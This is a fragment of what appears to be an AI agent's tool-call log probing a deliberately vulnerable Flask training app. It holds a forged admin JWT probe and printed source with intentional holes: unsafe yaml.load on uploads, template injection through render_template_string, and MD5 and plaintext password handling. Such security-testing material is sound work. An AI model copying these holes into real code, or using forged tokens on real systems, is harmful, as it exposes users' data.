+        "output": "<artifact name=\"response R45\">\n{\"request_id\": \"R45\", \"status\": 200, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n<head>\\n    <title>Website</title>\\n<style>\\n@import url(http://fonts.googleapis.com/css?family=Amatic+SC:700);\\n \\nbody{\\n    text-align: center;    \\n}\\nh1{\\n    font-family: 'Amatic SC', cursive;\\n    font-weight: normal;\\n    color: #FF4500;\\n    font-size: 2.5em;\\n}\\n \\n</style>\\n \\n</head>\\n<body>\\n \\n \\n<div class=\\\"block1\\\">\\n<form action = \\\"/yaml_hammer\\\" method = \\\"POST\\\" enctype = \\\"multipart/form-data\\\">\\n\\t<h1>YAML </h1>\\n  \\t<h2>Here is an interesting quote for you: </h2>\\n  \\t<p>\\n\\t\\t\\\"The limits of my language are the limits of my mind. All I know is what I have words for.\\\"\\n  \\t</p>\\n      \\n         <input type = \\\"file\\\" name = \\\"file\\\" />\\n         <input type = \\\"submit\\\"/>\\n\\n<!--<img src=\\\"http://www.naturalprogramming.com/images/smilingpython.gif\\\">-->\\n</div>\\n\\n \\n</body>\\n</html>\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1687,
+        "tokens_out": 573
+      },
+      {
+        "step": 23,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "yaml": "probe: harmless"
+          },
+          "method": "POST",
+          "path": "/yaml_hammer"
+        },
+        "output": "<artifact name=\"response R46\">\n{\"request_id\": \"R46\", \"status\": 400, \"headers\": {\"Content-Type\": \"text/html\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE HTML PUBLIC \\\"-//W3C//DTD HTML 3.2 Final//EN\\\">\\n<title>400 Bad Request</title>\\n<h1>Bad Request</h1>\\n<p>The browser (or proxy) sent a request that this server could not understand.</p>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1687,
+        "tokens_out": 573
+      },
+      {
+        "step": 24,
+        "tool": "grep",
+        "input": {
+          "pattern": "yaml|xxe|files|request.data|fromstring|parse"
+        },
+        "output": "<artifact name=\"grep\">\napp/app.py:13: import yaml\napp/app.py:284: @app.route(\"/xxe\")\napp/app.py:290: @app.route(\"/xxe_uploader\", methods=['GET', 'POST'])  # /<string:name>/\")\napp/app.py:294: f = request.files['file']\napp/app.py:310: @app.route(\"/yaml\")\napp/app.py:311: def yaml_upload():\napp/app.py:313: 'yaml_test.html')\napp/app.py:315: @app.route(\"/yaml_hammer\", methods = ['POST'])\napp/app.py:316: def yaml_hammer():\napp/app.py:318: f = request.files['file']\napp/app.py:329: ydata = yaml.load(y)\n</artifact>",
+        "error": false,
+        "tokens_in": 2279,
+        "tokens_out": 289
+      },
+      {
+        "step": 25,
+        "tool": "read_file",
+        "input": {
+          "end": 339,
+          "path": "app/app.py",
+          "start": 284
+        },
+        "output": "<artifact name=\"app/app.py:284-339 of 339\">\n 284 | @app.route(\"/xxe\")\n 285 | def index():\n 286 |     return render_template(\n 287 |         'test.html')\n 288 | \n 289 | \n 290 | @app.route(\"/xxe_uploader\", methods=['GET', 'POST'])  # /<string:name>/\")\n 291 | def hello():\n 292 |     if request.method == 'POST':\n 293 | \n 294 |         f = request.files['file']\n 295 |         rand = random.randint(1, 100)\n 296 |         fname = secure_filename(f.filename)\n 297 |         fname = str(rand) + fname  # change file name\n 298 |         cwd = os.getcwd()\n 299 |         file_path = cwd + '/Files/' + fname\n 300 |         f.save(file_path)  # save file locally\n 301 | \n 302 |         # Access saved file\n 303 |         document = Document(file_path)\n 304 |         for para in document.paragraphs:\n 305 |             print (para.text)  # '\\n\\n'.join([para.text for paragraph in document.paragraphs])\n 306 | \n 307 |     # return \"file uploaded successfully\"\n 308 |     return render_template('view.html', name=para.text)\n 309 | \n 310 | @app.route(\"/yaml\")\n 311 | def yaml_upload():\n 312 |     return render_template(\n 313 |         'yaml_test.html')\n 314 | \n 315 | @app.route(\"/yaml_hammer\", methods = ['POST'])\n 316 | def yaml_hammer():\n 317 |     if request.method == \"POST\":\n 318 |         f = request.files['file']\n 319 |         rand = random.randint(1, 100)\n 320 |         fname = secure_filename(f.filename)\n 321 |         fname = str(rand) + fname  # change file name\n 322 |         cwd = os.getcwd()\n 323 |         file_path = cwd + '/Files/' + fname\n 324 |         f.save(file_path)  # save file locally\n 325 | \n 326 |         with open(file_path, 'r') as yfile:\n 327 |             y = yfile.read()\n 328 | \n 329 |         ydata = yaml.load(y)\n 330 | \n 331 |     return render_template('view.html', name = json.dumps(ydata))\n 332 | \n 333 | \n 334 | \n 335 | if __name__ == \"__main__\":\n 336 |     http_server = HTTPServer(WSGIContainer(app))\n 337 |     http_server.listen(app_port)\n 338 |     IOLoop.instance().start()\n 339 |     # app.run(debug = True, host = '0.0.0.0', port = app_port)\n</artifact>",
+        "error": false,
+        "tokens_in": 374,
+        "tokens_out": 72
+      },
+      {
+        "step": 26,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "file": "probe: harmless"
+          },
+          "form": true,
+          "method": "POST",
+          "path": "/yaml_hammer"
+        },
+        "output": "<artifact name=\"response R47\">\n{\"request_id\": \"R47\", \"status\": 400, \"headers\": {\"Content-Type\": \"text/html\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE HTML PUBLIC \\\"-//W3C//DTD HTML 3.2 Final//EN\\\">\\n<title>400 Bad Request</title>\\n<h1>Bad Request</h1>\\n<p>The browser (or proxy) sent a request that this server could not understand.</p>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3461,
+        "tokens_out": 1060
+      },
+      {
+        "step": 26,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "file": "<?xml version=\"1.0\"?><r>hi</r>"
+          },
+          "form": true,
+          "method": "POST",
+          "path": "/xxe_uploader"
+        },
+        "output": "<artifact name=\"response R48\">\n{\"request_id\": \"R48\", \"status\": 400, \"headers\": {\"Content-Type\": \"text/html\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE HTML PUBLIC \\\"-//W3C//DTD HTML 3.2 Final//EN\\\">\\n<title>400 Bad Request</title>\\n<h1>Bad Request</h1>\\n<p>The browser (or proxy) sent a request that this server could not understand.</p>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3461,
+        "tokens_out": 1060
+      },
+      {
+        "step": 27,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/get/3"
+        },
+        "output": "<artifact name=\"response R49\">\n{\"request_id\": \"R49\", \"status\": 403, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"Not Authenticated!\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2455,
+        "tokens_out": 777
+      },
+      {
+        "step": 27,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "GET",
+          "path": "/get/999"
+        },
+        "output": "<artifact name=\"response R50\">\n{\"request_id\": \"R50\", \"status\": 404, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"No Customer Found\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2455,
+        "tokens_out": 777
+      },
+      {
+        "step": 27,
+        "tool": "grep",
+        "input": {
+          "pattern": "redirect|next|url_for|render_template_string|request.url"
+        },
+        "output": "<artifact name=\"grep\">\napp/app.py:1: from flask import session, Flask, jsonify, request, Response, render_template, render_template_string, url_for\napp/app.py:112: ''' % request.url\napp/app.py:114: return render_template_string(template, dir = dir, help = help, locals = locals),404\napp/app.py:128: url = url_for(rule.endpoint, **(rule.defaults or {}))\napp/app.py:281: return render_template_string(template, dir=dir, help=help, locals=locals), 404\n</artifact>",
+        "error": false,
+        "tokens_in": 2455,
+        "tokens_out": 777
+      },
+      {
+        "step": 28,
+        "tool": "read_file",
+        "input": {
+          "end": 145,
+          "path": "app/app.py",
+          "start": 104
+        },
+        "output": "<artifact name=\"app/app.py:104-145 of 339\">\n 104 |     <head>\n 105 |     <title>Error</title>\n 106 |     </head>\n 107 |     <body>\n 108 |     <h1>Oops that page doesn't exist!!</h1>\n 109 |     <h3>%s</h3>\n 110 |     </body>\n 111 |     </html>\n 112 |     ''' % request.url\n 113 | \n 114 |     return render_template_string(template, dir = dir, help = help, locals = locals),404\n 115 | \n 116 | def has_no_empty_params(rule):\n 117 |     default = rule.defaults if rule.defaults is not None else ()\n 118 |     arguments = rule.arguments if rule.arguments is not None else ()\n 119 |     return len(default) >= len(arguments)\n 120 | \n 121 | @app.route('/', methods = ['GET'])\n 122 | def sitemap():\n 123 |     links = []\n 124 |     for rule in app.url_map.iter_rules():\n 125 |         print(rule)\n 126 |         if (\"GET\" in rule.methods or \"POST\" in rule.methods) and has_no_empty_params(rule):\n 127 |             if not 'static' in rule.endpoint:\n 128 |                 url = url_for(rule.endpoint, **(rule.defaults or {}))\n 129 |                 links.append((url, rule.endpoint, ','.join(rule.methods)))\n 130 | \n 131 |     return render_template('index.html', urls = links)\n 132 | \n 133 | \n 134 | @app.route('/register/user', methods = ['POST'])\n 135 | def reg_customer():\n 136 |     try:\n 137 |         content = request.json\n 138 |         if content:\n 139 |             username = content['username']\n 140 |             password = content['password']\n 141 |             hash_pass = hashlib.md5(password).hexdigest()\n 142 |             new_user = User(username, hash_pass)\n 143 |             db.session.add(new_user)\n 144 |             db.session.commit()\n 145 |             user_created = 'User: {0} has been created'.format(username)\n</artifact>",
+        "error": false,
+        "tokens_in": 3389,
+        "tokens_out": 227
+      },
+      {
+        "step": 28,
+        "tool": "read_file",
+        "input": {
+          "end": 284,
+          "path": "app/app.py",
+          "start": 262
+        },
+        "output": "<artifact name=\"app/app.py:262-284 of 339\">\n 262 |                     # mycust = Customer.query.filter_by(username = search_term).first()\n 263 |                     # return jsonify({'Customer': mycust.username, 'First Name': mycust.first_name}),200\n 264 | \n 265 |                     search_query = db.engine.execute(str_query)\n 266 |                     for result in search_query:\n 267 |                         results.append(list(result))\n 268 |                     print(results)\n 269 |                     return jsonify(results),200\n 270 |                 except Exception as e:\n 271 |                     template = '''<html>\n 272 |                         <head>\n 273 |                         <title>Error</title>\n 274 |                         </head>\n 275 |                         <body>\n 276 |                         <h1>Oops Error Occurred</h1>\n 277 |                         <h3>%s</h3>\n 278 |                         </body>\n 279 |                         </html>\n 280 |                         ''' % str(e)\n 281 |                     return render_template_string(template, dir=dir, help=help, locals=locals), 404\n 282 | \n 283 | \n 284 | @app.route(\"/xxe\")\n</artifact>",
+        "error": false,
+        "tokens_in": 3389,
+        "tokens_out": 227
+      },
+      {
+        "step": 29,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/"
+        },
+        "output": "<artifact name=\"response R51\">\n{\"request_id\": \"R51\", \"status\": 200, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE html>\\n<html lang=\\\"en\\\">\\n<head>\\n    <meta charset=\\\"UTF-8\\\">\\n    <title>Index Page</title>\\n</head>\\n<body>\\n    <p>You have reached the Vulnerable App.</p>\\n    <p>Here are the list of urls you would need while using this application</p>\\n    <ul>\\n        \\n            <li><a href = \\\"/register/customer\\\">/register/customer</a> - reg_user - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/register/user\\\">/register/user</a> - reg_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/fetch/customer\\\">/fetch/customer</a> - fetch_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/xxe_uploader\\\">/xxe_uploader</a> - hello - Allowed Methods: HEAD,POST,OPTIONS,GET</li>\\n        \\n            <li><a href = \\\"/yaml_hammer\\\">/yaml_hammer</a> - yaml_hammer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/search\\\">/search</a> - search_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n           \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2977,
+        "tokens_out": 214
+      },
+      {
+        "step": 30,
+        "tool": "read_file",
+        "input": {
+          "end": 196,
+          "path": "app/app.py",
+          "start": 145
+        },
+        "output": "<artifact name=\"app/app.py:145-196 of 339\">\n 145 |             user_created = 'User: {0} has been created'.format(username)\n 146 |             return jsonify({'Created': user_created}),200\n 147 |     except Exception as e:\n 148 |         return jsonify({'Error': str(e.message)}),404\n 149 | \n 150 | @app.route('/register/customer', methods = ['POST'])\n 151 | def reg_user():\n 152 |     try:\n 153 |         content = request.json\n 154 |         if content:\n 155 |             username = content['username']\n 156 |             password = content['password']\n 157 |             first_name = content['first_name']\n 158 |             last_name = content['last_name']\n 159 |             email = content['email']\n 160 |             ccn = content['ccn']\n 161 |             cust = Customer(first_name, last_name, email, username, password, ccn)\n 162 |             db.session.add(cust)\n 163 |             db.session.commit()\n 164 |             user_created = 'Customer: {0} has been created'.format(username)\n 165 |             return jsonify({'Created': user_created}),200\n 166 |     except Exception as e:\n 167 |         return jsonify({'Error': str(e.message)}),404\n 168 | \n 169 | \n 170 | @app.route('/login', methods = ['POST'])\n 171 | def login():\n 172 |     '''\n 173 |     You will need to authenticate to this URI first. You will need to pass a JSON body with a username and password key.\n 174 |     If you enter a valid username and password, a JWT token is returned in the HTTP Response in the Authorization header.\n 175 |     This token can be used for subsequent requests.\n 176 |     '''\n 177 |     try:\n 178 |         content = request.json\n 179 |         print(content)\n 180 |         username = content['username']\n 181 |         password = content['password']\n 182 |         auth_user = User.query.filter_by(username = username, password = password).first()\n 183 |         if auth_user:\n 184 |             auth_token = jwt.encode({'user': username, 'exp': get_exp_date(), 'nbf': datetime.datetime.utcnow(), 'iss': 'we45', 'iat': datetime.datetime.utcnow()}, app.config['SECRET_KEY_HMAC'], algorithm='HS256')\n 185 |             resp = Response(json.dumps({'Authenticated': True, \"User\": username}))\n 186 |             #resp.set_cookie('SESSIONID', auth_token)\n 187 |             resp.headers['Authorization'] = \"{0}\".format(auth_token)\n 188 |             resp.status_code = 200\n 189 |             resp.mimetype = 'application/json'\n 190 |             return resp\n 191 |         else:\n 192 |             return jsonify({'Error': 'No User here...'}),404\n 193 |     except:\n 194 |         return jsonify({'Error': 'Unable to recognize Input'}),404\n 195 | \n 196 | @app.route('/fetch/customer', methods = ['POST'])\n</artifact>",
+        "error": false,
+        "tokens_in": 2670,
+        "tokens_out": 144
+      }
+    ]
+  }
+]
